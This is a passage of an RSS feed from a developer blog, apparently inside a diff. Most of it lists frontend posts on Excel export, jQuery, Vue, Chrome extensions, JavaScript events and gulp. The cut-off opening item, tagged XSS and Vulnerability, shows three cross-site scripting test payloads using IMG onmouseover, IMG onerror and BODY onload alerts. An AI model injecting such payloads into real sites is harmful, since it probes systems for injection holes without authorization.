+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;&amp;lt;&lt;/span&gt;&lt;span class="nx"&gt;IMG&lt;/span&gt; &lt;span class="nx"&gt;onmouseover&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;alert(&amp;#39;xxs&amp;#39;)&amp;#34;&lt;/span&gt;&lt;span class="o"&gt;&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;&amp;lt;&lt;/span&gt;&lt;span class="nx"&gt;IMG&lt;/span&gt; &lt;span class="nx"&gt;SRC&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="sr"&gt;/ onerror=&amp;#34;alert(String.fromCharCode(88,83,83))&amp;#34;&amp;gt;&amp;lt;/img&lt;/span&gt;&lt;span class="o"&gt;&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;&amp;lt;&lt;/span&gt;&lt;span class="nx"&gt;BODY&lt;/span&gt; &lt;span class="nx"&gt;ONLOAD&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="nx"&gt;alert&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;XSS&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;&lt;span class="o"&gt;&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Event list:&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Security</category><category>XSS</category><category>R&amp;D</category><category>Vulnerability</category><category>Frontend</category></item><item><title>Quickly Export Excel Files in Web Development (with Code)</title><link>https://www.chenshaowen.com/en/blog/how-to-export-excel-quickly-in-web-development.html</link><pubDate>Thu, 18 May 2017 17:51:05 +0000</pubDate><atom:modified>Thu, 18 May 2017 17:51:05 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/how-to-export-excel-quickly-in-web-development.html</guid><description>&lt;blockquote&gt;
+&lt;p&gt;In web development you often run into the need to export data. This post mainly covers how to quickly export data and save it as an Excel file.&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;h2 id="1-frontend"&gt;1. Frontend&lt;/h2&gt;
+&lt;p&gt;In web development, formatted data is usually displayed as a table. Below is an employee salary table; we will use exporting this data as the example.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Django</category><category>Frontend</category><category>Data</category><category>Demo</category></item><item><title>jQuery Plugin Development</title><link>https://www.chenshaowen.com/en/blog/plugin-development-of-jquery.html</link><pubDate>Sun, 05 Mar 2017 17:16:43 +0000</pubDate><atom:modified>Sun, 05 Mar 2017 17:16:43 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/plugin-development-of-jquery.html</guid><description>&lt;h2 id="1-features-of-jquery"&gt;1. Features of jQuery&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;jQuery eliminates browser compatibility issues&lt;/li&gt;
+&lt;li&gt;Traversing the DOM tree and selecting elements&lt;/li&gt;
+&lt;li&gt;A large plugin library&lt;/li&gt;
+&lt;li&gt;A utility function library, such as $.type(), $.extent(), and so on&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;The core function of jQuery usually refers to a factory object, that is, the jQuery() function, or its more commonly used alias, the $() function.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>JavaScript</category><category>jQuery</category><category>R&amp;D</category><category>Plugin</category><category>Learning</category></item><item><title>Professional jQuery</title><link>https://www.chenshaowen.com/en/blog/book/professional-jquery.html</link><pubDate>Sun, 05 Mar 2017 15:39:16 +0000</pubDate><atom:modified>Sun, 05 Mar 2017 15:39:16 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/book/professional-jquery.html</guid><description>&lt;p&gt;English title: Professional jQuery&lt;/p&gt;
+&lt;p&gt;Author: [US] Otero, [US] Lawrence&lt;/p&gt;
+&lt;p&gt;Publisher: Tsinghua University Press&lt;/p&gt;
+&lt;p&gt;Translator: Shi Hongbin&lt;/p&gt;
+&lt;p&gt;Publication year: 2013-04&lt;/p&gt;
+&lt;p&gt;ISBN: 9787302317845&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://www.chenshaowen.com/blog/images/2017/03/professional-jquery.jpg" alt=""&gt;&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Books</category><category>JavaScript</category><category>Frontend</category><category>Learning</category></item><item><title>Vuejs Getting Started Practice</title><link>https://www.chenshaowen.com/en/blog/101-about-vuejs.html</link><pubDate>Mon, 02 Jan 2017 19:55:16 +0000</pubDate><atom:modified>Mon, 02 Jan 2017 19:55:16 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/101-about-vuejs.html</guid><description>&lt;h2 id="1-what-problem-we-ran-into"&gt;1. What Problem We Ran Into&lt;/h2&gt;
+&lt;p&gt;If the features you implement are simple and both development and maintenance are easy, there would be no research into design patterns, frameworks, and related topics. It is precisely because Web systems are complex, requirements change quickly, there is a lot of reuse, there are many developers, and personnel handovers are frequent. We need a certain set of agreed rules to avoid the risks that arise in these areas.&lt;br /&gt;
+Much of the research work goes into the system level: separating the UI layer, the logic layer, and the data layer; and the developer level: separating the frontend and the backend.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Vue</category><category>Vuejs</category><category>Learning</category><category>R&amp;D</category></item><item><title>Case Study: Interaction Optimization for a Tool-Type Product</title><link>https://www.chenshaowen.com/en/blog/how-to-create-excellent-product-interaction.html</link><pubDate>Wed, 28 Dec 2016 20:05:13 +0000</pubDate><atom:modified>Wed, 28 Dec 2016 20:05:13 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/how-to-create-excellent-product-interaction.html</guid><description>&lt;blockquote&gt;
+&lt;p&gt;My role covers full-stack development: I not only write backend logic in Python, but also build the frontend pages and interactions myself. The programs we develop are deployed on a PaaS platform, and since the developers are not professional frontend engineers, a Dreamweaver-like tool is provided to lower the barrier to entry. It lets developers quickly build pages by dragging and copying, and then move on to writing the backend program. The original intent of this development mechanism was to speed things up, but as applications become more polished, a way of working that only implements functionality and ignores the interaction experience will not last. Hence this optimization write-up. There are no psychological theories of every kind here, only a set of before-and-after optimization cases, which I hope will be helpful to your interaction design.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Sharing</category><category>Frontend</category><category>Product</category><category>R&amp;D</category><category>Interaction</category><category>UX</category></item><item><title>Chrome Extension Development</title><link>https://www.chenshaowen.com/en/blog/how-to-develop-chrome-plugin.html</link><pubDate>Sun, 04 Dec 2016 15:19:06 +0000</pubDate><atom:modified>Sun, 04 Dec 2016 15:19:06 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/how-to-develop-chrome-plugin.html</guid><description>&lt;h2 id="1-ways-to-extend-chrome-extensions-plugins-apps"&gt;1. Ways to Extend Chrome: Extensions, Plugins, Apps&lt;/h2&gt;
+&lt;p&gt;Google Chrome has come a long way. It is no longer just a browser but more like a &lt;strong&gt;platform&lt;/strong&gt;, where you can install the services you need in a personalized way, and through which you can also publish services of your own. Today there are three main ways to extend the browser&amp;rsquo;s functionality:&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Development</category><category>Frontend</category><category>Chrome</category><category>Extension</category></item><item><title>Professional JavaScript for Web Developers (3rd Edition)</title><link>https://www.chenshaowen.com/en/blog/book/professional-javascript-for-web.html</link><pubDate>Sat, 03 Dec 2016 11:44:19 +0000</pubDate><atom:modified>Sat, 03 Dec 2016 11:44:19 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/book/professional-javascript-for-web.html</guid><description>&lt;p&gt;English title: Professional JavaScript for Web&lt;/p&gt;
+&lt;p&gt;Author: [US] Nicholas C. Zakas&lt;/p&gt;
+&lt;p&gt;Publisher: Turing Programming Series&lt;/p&gt;
+&lt;p&gt;Publication year: 2012-3-29&lt;/p&gt;
+&lt;p&gt;ISBN: 9787115275790&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://www.chenshaowen.com/blog/images/2017/05/javascript-logo.png" alt=""&gt;&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Books</category><category>Frontend</category><category>JavaScript</category><category>Learning</category></item><item><title>JavaScript Event Handling Mechanism</title><link>https://www.chenshaowen.com/en/blog/js-event-handle-mechanism.html</link><pubDate>Tue, 29 Nov 2016 21:45:06 +0000</pubDate><atom:modified>Tue, 29 Nov 2016 21:45:06 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/js-event-handle-mechanism.html</guid><description>&lt;h2 id="1-event-handling-models-bubbling-and-capturing"&gt;1. Event Handling Models: Bubbling and Capturing&lt;/h2&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-html" data-lang="html"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;&amp;lt;&lt;/span&gt;&lt;span class="nt"&gt;div&lt;/span&gt; &lt;span class="na"&gt;id&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;&amp;#34;outer&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="p"&gt;&amp;lt;&lt;/span&gt;&lt;span class="nt"&gt;p&lt;/span&gt; &lt;span class="na"&gt;id&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;&amp;#34;inner&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;&amp;gt;&lt;/span&gt;Click!&lt;span class="p"&gt;&amp;lt;/&lt;/span&gt;&lt;span class="nt"&gt;p&lt;/span&gt;&lt;span class="p"&gt;&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;&amp;lt;/&lt;/span&gt;&lt;span class="nt"&gt;div&lt;/span&gt;&lt;span class="p"&gt;&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;In the code above, a div element contains a p child element. If both elements have a click handler, how do we know which one will be triggered first?&lt;/p&gt;
+&lt;p&gt;To solve this problem, Microsoft and Netscape proposed two almost completely opposite concepts.&lt;br /&gt;
+Event bubbling and event capturing were proposed by Microsoft and Netscape respectively; both concepts exist to solve the problem of the event flow (the order in which events occur) within a page.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>JavaScript</category><category>Events</category><category>R&amp;D</category></item><item><title>Frontend Automated Build Tool gulpjs</title><link>https://www.chenshaowen.com/en/blog/front-auto-build-tools-gulp.html</link><pubDate>Tue, 28 Jun 2016 21:59:04 +0000</pubDate><atom:modified>Tue, 28 Jun 2016 21:59:04 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/front-auto-build-tools-gulp.html</guid><description>&lt;h2 id="1-frontend-automated-build-tools"&gt;1. Frontend Automated Build Tools&lt;/h2&gt;
+&lt;p&gt;When dealing with frontend scenarios, you write CSS with Less, HTML with Jade, modularize with Browserify, and add MD5 hashes to resources for non-overwriting deployments. If all this work were done purely by hand, the efficiency would be extremely low. A frontend automated build tool can configure this repetitive work once and then execute it over and over, greatly improving development efficiency.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>gulp</category><category>Tools</category><category>R&amp;D</category><category>Build</category><category>Learning</category><category>Automation</category></item></channel></rss>
